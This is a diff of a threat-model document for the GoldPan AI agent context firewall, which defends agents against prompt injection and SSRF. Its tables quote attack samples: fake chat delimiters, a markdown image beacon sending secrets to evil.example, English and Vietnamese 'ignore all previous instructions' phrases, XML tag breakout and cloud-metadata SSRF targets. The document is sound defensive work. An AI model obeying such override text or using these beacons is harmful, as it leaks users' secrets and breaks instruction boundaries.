@@ -1,4 +1,4 @@
-# GoldPan AI v3.0 — Agent Context Firewall Threat Model
+# GoldPan AI v3.3.1 — Agent Context Firewall Threat Model
 
 ## 1. Purpose & Security Boundary
 
@@ -10,7 +10,7 @@ The **Agent Context Firewall** (`backend/goldpan/firewall/context_firewall.py`) 
 
 ## 2. In-Scope Attack Vectors & Mitigations
 
-| Layer | Attack Vector | Threat Mechanism | Mitigation in GoldPan v3.0 | Signal ID |
+| Layer | Attack Vector | Threat Mechanism | Mitigation in GoldPan v3.3.1 | Signal ID |
 | :--- | :--- | :--- | :--- | :--- |
 | **L1: HTML/CSS DOM** | Hidden DOM elements | `display:none`, `visibility:hidden`, `opacity:0` | Stripped from DOM tree *before* Trafilatura/BS4 text extraction | `css_display_none`, `css_visibility_opacity` |
 | **L1: HTML/CSS DOM** | Micro-font & White-on-White | `font-size:0px`, `color:#fff; background:#fff` | Decomposed prior to text extraction | `css_zero_font_white` |
@@ -23,7 +23,8 @@ The **Agent Context Firewall** (`backend/goldpan/firewall/context_firewall.py`) 
 | **L4: Control Delimiters & Exfil** | Fake Chat/System Delimiters | `<\|im_start\|>system`, `<\|im_end\|>`, `[INST]`, `<<SYS>>` | Neutralized to prevent chat-template breakout | `fake_chat_delimiter` |
 | **L4: Control Delimiters & Exfil** | Markdown Image Exfiltration Beacons | `![tracker](https://evil.example/log?secret=...)` | Replaced with `[Blocked External Image Beacon: ...]` so agent UIs do not auto-fetch exfil URLs | `markdown_exfil_beacon` |
 | **L5: Semantic Overrides** | Imperative Instruction Hijacking (EN & VI) | Unquoted imperative overrides (`Ignore all previous instructions...`, `Bỏ qua tất cả hướng dẫn trước đó...`) | Context-aware risk scoring (`risk_score` `0.0–1.0`) with Hard-Negative academic context discrimination | `semantic_override_en`, `semantic_override_vi` |
-| **L6: MCP Output Boundary** | Context Confusion | Agent treats retrieved RAG chunks as trusted system instructions | Wraps untrusted outputs in `<untrusted_document_content ...>` XML Spotlighting tags + `_meta.provenance.firewall` | MCP Spotlighting |
+| **L6: MCP Output Boundary** | Context Confusion & XML Breakout | Agent treats retrieved RAG chunks as trusted system instructions, or payload injects `</untrusted_document_content>` / hostile attribute quotes | Wraps untrusted outputs in `<untrusted_document_content ... nonce="...">` XML Spotlighting tags with `html.escape(..., quote=True)` on attributes, embedded tag escaping (`&lt;untrusted_document_content` / `&lt;/untrusted_document_content`), and `_meta.provenance.firewall` | MCP Spotlighting |
+| **L7: Network / SSRF Boundary** | Private IP, Metadata & Redirect SSRF | Crafted URL or `3xx` redirect targets loopback (`localhost`, `127.0.0.1`, `[::1]`), RFC1918 private ranges, or cloud metadata (`169.254.169.254`, `metadata.google.internal`) | `_validate_url()` enforces `http`/`https` scheme, blocks metadata/local hostnames and private/loopback/link-local/multicast/reserved/unspecified literal & DNS-resolved IPs (including IPv4-mapped IPv6); `_safe_http_get()` disables auto-redirects and re-validates every `3xx` `Location`; Playwright `page.route("**/*", ...)` aborts forbidden `http(s)` subrequests. Opt-in override: `GOLDPAN_ALLOW_PRIVATE_URLS=1`. | SSRF Guardrail |
 
 ---
 
@@ -35,7 +36,7 @@ GoldPan supports three explicit firewall modes via `--firewall-mode` (CLI), `fir
    - Deterministically strips structural/invisible payloads (L1–L4: hidden CSS/DOM, PDF/DOCX stealth text, Unicode Tags/Bidi/Zero-Width, fake chat delimiters, markdown exfil beacons).
    - Evaluates L5 semantic override patterns and records `risk_score` (`0.0–1.0`) and `signals` in `_meta.provenance.firewall` **without blindly deleting visible sentences**. This guarantees **0% False Positive Rate (FPR)** on legitimate cybersecurity papers, OWASP LLM01 guides, and developer documentation that quote prompt injection phrases academically.
 2. **`audit`:**
-   - Non-destructive observation mode. Modifies zero bytes of the document while computing the full `FirewallReport` (`risk_score`, `is_suspicious`, `signals`) for security auditing (`goldpan kb audit`).
+   - Non-destructive observation mode. Modifies zero bytes of the document while computing the full `FirewallReport` (`risk_score`, `is_suspicious`, `signals`) for security auditing (`goldpan audit`, multi-collection `audit_kb()` across local E5, Gemini, and legacy collections if present).
 3. **`strict`:**
    - Zero-tolerance enforcement mode. Raises `PromptInjectionBlockedError` immediately if any structural/steganographic signal is detected or if `risk_score >= 0.7`.
 
@@ -43,7 +44,7 @@ GoldPan supports three explicit firewall modes via `--firewall-mode` (CLI), `fir
 
 ## 4. Provenance Contract (`_meta.provenance`)
 
-Every document processed by GoldPan or returned via MCP tools (`pan_url`, `pan_file`, `query_knowledge_base`) attaches explicit untrusted-content provenance:
+Every document processed by GoldPan or returned via MCP tools (`goldpan_extract`, `goldpan_kb_search`, `goldpan_scan_repo`, `goldpan_ocr`, `goldpan_kb_ingest`) attaches explicit untrusted-content provenance:
 
 ```json
 {
@@ -68,7 +69,7 @@ Every document processed by GoldPan or returned via MCP tools (`pan_url`, `pan_f
 
 ## 5. Repository Ingestion & Codebase Prompt Injection Defense (`goldpan scan`)
 
-With GoldPan v3.3.0, the firewall boundary expands from web and document RAG ingestion to **entire source code repositories**. When developer agents (Claude Code, Cursor, Copilot, Antigravity) ingest untrusted third-party repositories or packaged context files (e.g., via Repomix), malicious actors can compromise agent behavior through code-level injection vectors:
+With GoldPan v3.3.x, the firewall boundary expands from web and document RAG ingestion to **entire source code repositories**. When developer agents (Claude Code, Cursor, Copilot, Antigravity) ingest untrusted third-party repositories or packaged context files (e.g., via Repomix), malicious actors can compromise agent behavior through code-level injection vectors:
 
 | Codebase Threat Vector | Attack Mechanism | Detection & Defense |
 | :--- | :--- | :--- |
@@ -95,4 +96,6 @@ In accordance with epistemic rigor, GoldPan explicitly documents what this firew
 
 1. **Purely Semantic Social Engineering Without Structural/Imperative Signatures:** If a visible, plain-text document persuades an LLM through subtle narrative manipulation or poisoned factual claims (data poisoning) without using hidden DOM/Unicode layers, control delimiters, or imperative override framing, deterministic sanitization cannot judge factual truth. Downstream agents must still enforce tool-call authorization boundaries.
 2. **Adversarial Visual Perturbations in Raster Images:** Pixel-level adversarial patches inside `.png`/`.jpg` files targeting multimodal vision encoders are outside the text/DOM firewall scope.
-3. **Downstream Agent Tool Execution Privileges:** Spotlighting (`<untrusted_document_content>`) and `_meta.provenance.untrusted_content = true` signal to the host agent that retrieved data is untrusted, but the host orchestrator remains responsible for requiring human-in-the-loop confirmation before executing destructive tools.
+3. **Downstream Agent Tool Execution Privileges:** Spotlighting (`<untrusted_document_content nonce="...">` with attribute and embedded-tag escaping) and `_meta.provenance.untrusted_content = true` signal to the host agent that retrieved data is untrusted, but the host orchestrator remains responsible for requiring human-in-the-loop confirmation before executing destructive tools.
+4. **REST API Exposure & CORS:** By default, the FastAPI backend restricts CORS to `http://localhost:3000` and `http://127.0.0.1:3000` (configurable via `GOLDPAN_CORS_ORIGINS`), avoiding wildcard `*` origins with `allow_credentials=True`. `POST /api/kb/ingest` applies `AgentContextFirewall` before persisting `KB/*.md` or vectors (returning HTTP `422` when `firewall_mode="strict"` blocks an injection).
+5. **Opt-In Intranet Scraping:** Setting `GOLDPAN_ALLOW_PRIVATE_URLS=1` intentionally disables private/loopback SSRF filtering for trusted internal networks; leave it unset in multi-tenant or untrusted environments.
